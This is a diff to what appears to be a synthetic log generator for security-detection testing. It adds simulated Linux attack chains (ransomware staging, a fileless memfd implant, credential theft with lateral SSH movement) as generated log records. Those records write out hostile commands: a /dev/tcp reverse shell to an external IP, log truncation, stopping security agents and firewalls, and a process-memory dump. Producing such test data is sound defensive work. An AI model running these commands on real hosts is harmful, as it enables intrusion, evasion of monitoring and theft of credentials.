@@ -124,6 +124,9 @@ _THREATS = [
     {"event": "wip_wtmp_tamper",       "weight": 4},
     {"event": "wip_account_manipulation", "weight": 4},
     {"event": "wip_linux_killchain",   "weight": 2},
+    {"event": "wip_linux_ransomware_chain", "weight": 2},
+    {"event": "wip_linux_fileless_implant", "weight": 2},
+    {"event": "wip_linux_cred_theft_lateral", "weight": 2},
 ]
 
 
@@ -3015,6 +3018,142 @@ def _t_account_manipulation(config, ctx):
     return seq.lines()
 
 
+def _audit_syscall(seq, syscall, auid, ses, comm, exe, key="exec"):
+    """One auditd SYSCALL record with an explicit comm/exe (for fileless / masquerade stages of
+    an attack path). Only where auditd runs."""
+    if not seq.host.get("auditd"):
+        return
+    serial, ppid, p = random.randint(100000, 999999), _pid(), _pid()
+    seq.add(_USER, _INFO, "audispd", lambda dt: (
+        f'type=SYSCALL msg=audit({dt.timestamp():.3f}:{serial}): arch=c000003e syscall={syscall} '
+        f'success=yes exit=0 a0=7ffc{random.randint(0, 0xffffffff):08x} a1=0 a2=0 a3=0 items=0 '
+        f'ppid={ppid} pid={p} auid={auid} uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 '
+        f'tty=pts{ses % 4} ses={ses} comm="{comm}" exe="{exe}" {_SUBJ} key="{key}"'))
+
+
+# ── Attack paths: multi-stage intrusions that chain the threats into one story ────
+
+def _t_linux_ransomware_chain(config, ctx):
+    """ATTACK PATH -- Linux ransomware precursor on one host. An actor with sudo kills the
+    endpoint-security agents, harvests credentials, turns off the firewall, clears the logs, then
+    drops a cron reverse shell and a miner: the full staging a Linux ransomware operator runs
+    before encryption. One correlatable story on one host+actor (disable-security-tools ->
+    credential-harvest -> firewall-disable -> log-clearing -> impact)."""
+    seq, user, src, pid, port, sid, tty = _human_session(config, ctx)
+    h = seq.host
+    seq.gap(10, 60)
+    for agent in random.sample(_SECURITY_AGENTS, k=random.randint(3, 5)):
+        _sudo(seq, user, f"/usr/bin/systemctl stop {agent}", tty=tty)
+        seq.gap(0.3, 2)
+        _sudo_end(seq)
+    seq.gap(5, 30)
+    for _cat, cmd in random.sample(_CRED_HARVEST, k=random.randint(2, 3)):
+        _sudo(seq, user, cmd.format(u=user), tty=tty)
+        seq.gap(0.3, 2)
+        _sudo_end(seq)
+    seq.gap(5, 30)
+    _sudo(seq, user, "/usr/bin/systemctl stop firewalld" if _rhel(h) else "/usr/sbin/ufw disable", tty=tty)
+    seq.gap(0.2, 1)
+    _sudo_end(seq)
+    seq.gap(5, 30)
+    for lg in ("/var/log/auth.log", "/var/log/syslog", "/var/log/secure"):
+        _sudo(seq, user, f"/usr/bin/truncate -s0 {lg}", tty=tty)
+        seq.gap(0.2, 1)
+        _sudo_end(seq)
+    seq.gap(10, 60)
+    c2 = rare_external_ip()
+    _cron_run(seq, f"/bin/bash -c 'bash -i >& /dev/tcp/{c2}/443 0>&1'", user=user)
+    _pub_ext_flow(seq, c2, 443, "ssl", random.randint(2000, 40000), random.randint(2000, 90000),
+                  random.randint(120, 1800))
+    seq.gap(20, 90)
+    comm = random.choice(_MINER_COMMS)
+    _kernel(seq, _WARNING, f"msr: Write to unrecognized MSR 0x1a4 by {comm} (pid: {random.randint(2000, 90000)}).")
+    seq.gap(10, 60)
+    _ssh_close(seq, user, src, pid, port, sid)
+    return seq.lines()
+
+
+def _t_linux_fileless_implant(config, ctx):
+    """ATTACK PATH -- fileless Linux implant. After a foothold the actor compiles a loader in
+    /tmp, runs the payload straight from anonymous memory (memfd), the implant masquerades as a
+    kernel worker and opens a socket, it beacons to external C2, and a systemd unit is installed
+    for persistence. Needs an auditd host (gcc->/tmp->memfd exec -> [kworker] masquerade -> C2
+    flow -> systemd persistence)."""
+    seq, user, src, pid, port, sid, tty = _human_session(config, ctx, where=lambda h: h.get("auditd"))
+    if not seq.host.get("auditd"):
+        return seq.lines()
+    auid, ses = _uid(user), sid % 10000
+    tmp = f"/tmp/.sb-{random.randint(1000, 9999)}"
+    seq.gap(5, 30)
+    _audit_execve(seq, ["gcc", "-O2", "-o", f"{tmp}/loader", f"{tmp}/loader.c"], auid, ses,
+                  exe="/usr/bin/gcc", key="implant")
+    seq.gap(0.3, 2)
+    _audit_execve(seq, [f"{tmp}/loader"], auid, ses, exe=f"{tmp}/loader", key="implant")
+    seq.gap(0.2, 1)
+    _audit_syscall(seq, 59, auid, ses, "sshd", "/memfd:sshd (deleted)", key="implant")
+    seq.gap(1, 5)
+    name = random.choice(_MASQ_NAMES)
+    mexe = f"{tmp}/{name.strip('[]').split('/')[0]}"
+    _audit_syscall(seq, 59, auid, ses, name, mexe, key="implant")
+    _audit_syscall(seq, 41, auid, ses, name, mexe, key="implant")
+    c2 = rare_external_ip()
+    _pub_ext_flow(seq, c2, 443, "ssl", random.randint(1000, 8000), random.randint(1000, 20000),
+                  random.randint(60, 600))
+    seq.gap(5, 30)
+    _sudo(seq, user, "/usr/bin/systemctl enable --now sb-agent.service", tty=tty)
+    seq.gap(0.2, 1)
+    _sudo_end(seq)
+    _systemd(seq, "Started " + _systemd_ident(seq.host, "sb-agent.service", "SB Agent") + ".")
+    seq.gap(10, 60)
+    _ssh_close(seq, user, src, pid, port, sid)
+    return seq.lines()
+
+
+def _t_linux_cred_theft_lateral(config, ctx):
+    """ATTACK PATH -- credential theft to lateral movement across two hosts. On the first host the
+    actor escalates with a GTFOBins shell-out, dumps process memory and harvests key/cred files,
+    then reuses a stolen SSH key to pivot to a second host where a trojaned PATH binary is planted.
+    (LOLBin privesc -> proc-mem dump + credential harvest -> SSH lateral hop -> PATH hijack.)"""
+    hosts = [h for h in _hosts(config) if h.get("auditd")] or _hosts(config)
+    host0 = random.choice(hosts)
+    user, src = _person(config, ctx)
+    a = _Seq(host0)
+    pid, port = _pid(), _port()
+    sid0 = _ssh_open(a, user, src, _auth_method(user), pid, port, key=_key(user))
+    auid, ses, tty = _uid(user), sid0 % 10000, random.randint(0, 3)
+    a.gap(5, 30)
+    argv = random.choice(_LOLBIN_EXEC)
+    _audit_execve(a, argv, auid, ses, exe="/usr/bin/" + argv[0], key="privesc")
+    a.gap(1, 5)
+    target = random.randint(700, 4000)
+    _sudo(a, user, f"/usr/bin/dd if=/proc/{target}/mem bs=4096 skip=200 count=32 of=/tmp/.m", tty=tty)
+    a.gap(0.3, 2)
+    _sudo_end(a)
+    for _cat, cmd in random.sample(_CRED_HARVEST, k=2):
+        _sudo(a, user, cmd.format(u=user), tty=tty)
+        a.gap(0.3, 2)
+        _sudo_end(a)
+    a.gap(20, 90)
+    targets = [h for h in _hosts(config) if h is not host0] or [host0]
+    target_h = random.choice(targets)
+    b = _Seq(target_h)
+    pid2, port2 = _pid(), _port()
+    sid1 = _ssh_open(b, user, host0["ip"], "publickey", pid2, port2, key=_key(user))
+    b.gap(5, 30)
+    if target_h.get("auditd"):
+        for cmd in random.sample(_HIJACK_CMDS, k=2):
+            _audit_execve(b, [cmd], _uid(user), sid1 % 10000, exe=f"/home/{user}/.local/bin/{cmd}",
+                          key="pathhijack")
+            b.gap(0.3, 2)
+    else:
+        _sudo(b, user, f"/usr/bin/tee -a /home/{user}/.bashrc", tty=random.randint(0, 3))
+        b.gap(0.2, 1)
+        _sudo_end(b)
+    b.gap(10, 60)
+    _ssh_close(b, user, host0["ip"], pid2, port2, sid1)
+    return _multi([a, b], 30, 180)
+
+
 def _t_linux_killchain(config, ctx):
     """A full chain across feeds: an internet source brute-forces the exposed SFTP server,
     a partner account falls and its files are pulled, the credential is reused to pivot to
@@ -3110,6 +3249,9 @@ _THREAT_FUNCS = {
     "wip_wtmp_tamper":       _t_wtmp_tamper,
     "wip_account_manipulation": _t_account_manipulation,
     "wip_linux_killchain":   _t_linux_killchain,
+    "wip_linux_ransomware_chain": _t_linux_ransomware_chain,
+    "wip_linux_fileless_implant": _t_linux_fileless_implant,
+    "wip_linux_cred_theft_lateral": _t_linux_cred_theft_lateral,
 }
 
 
